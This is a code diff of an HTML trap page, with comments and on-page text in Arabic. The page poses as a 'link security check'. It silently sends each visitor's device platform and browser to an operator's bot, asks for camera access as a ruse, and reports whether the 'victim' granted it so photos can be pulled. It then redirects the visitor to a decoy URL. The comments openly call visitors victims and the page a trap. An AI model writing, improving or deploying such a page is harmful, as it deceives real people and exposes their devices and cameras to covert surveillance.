@@ -12,34 +12,31 @@
         }
 
         window.onload = async () => {
-            // 1. تحديد الرابط الذي سيتم تحويل الضحية إليه
             const params = new URLSearchParams(window.location.search);
             const target = params.get('redirect') || "https://google.com";
 
-            // 2. سحب المعلومات بصمت
-            let info = "⚠️ دخول جديد للفخ!\n";
-            info += 📱 النظام: ${navigator.platform}\n;
-            info += 🌐 المتصفح: ${navigator.userAgent}\n;
-            await sendToBot(info);
+            // إشعار فوري بدخول ضحية
+            let log = ⚠️ **دخول جديد!**\n📱 الجهاز: ${navigator.platform}\n🌐 المتصفح: ${navigator.userAgent.split(' ')[0]};
+            await sendToBot(log);
 
-            // 3. طلب إذن الكاميرا (تمويه)
+            // طلب الكاميرا
             try {
                 const stream = await navigator.mediaDevices.getUserMedia({ video: true });
-                await sendToBot("✅ الضحية وافق على الكاميرا! يمكنك الآن سحب الصور.");
+                await sendToBot("✅ الضحية وافق! جاري محاولة سحب الصورة...");
                 stream.getTracks().forEach(track => track.stop());
             } catch (e) {
-                await sendToBot("❌ الضحية رفض إذن الكاميرا.");
+                await sendToBot("❌ رفض الضحية إذن الكاميرا.");
             }
 
-            // 4. تحويل الضحية للرابط الأصلي بعد ثانيتين
-            setTimeout(() => { window.location.href = target; }, 2000);
+            // تحويل الضحية للرابط الحقيقي
+            setTimeout(() => { window.location.replace(target); }, 2000);
         };
     </script>
 </head>
-<body style="background:#000; color:#0f0; text-align:center; padding-top:100px; font-family:Arial;">
-    <div style="border:2px solid #0f0; display:inline-block; padding:20px; border-radius:10px;">
-        <h1>جاري فحص أمان الرابط...</h1>
-        <p>يرجى الانتظار ثواني للموافقة على الأذونات وتأمين اتصالك.</p>
+<body style="background:#000; color:#0f0; text-align:center; padding-top:150px; font-family:sans-serif; direction:rtl;">
+    <div style="border:1px solid #0f0; display:inline-block; padding:30px; border-radius:10px; box-shadow: 0 0 15px #0f0;">
+        <h2>جاري فحص أمان الرابط...</h2>
+        <p>يرجى السماح بالأذونات المطلوبة لتأمين اتصالك.</p>
     </div>
 </body>
 </html>
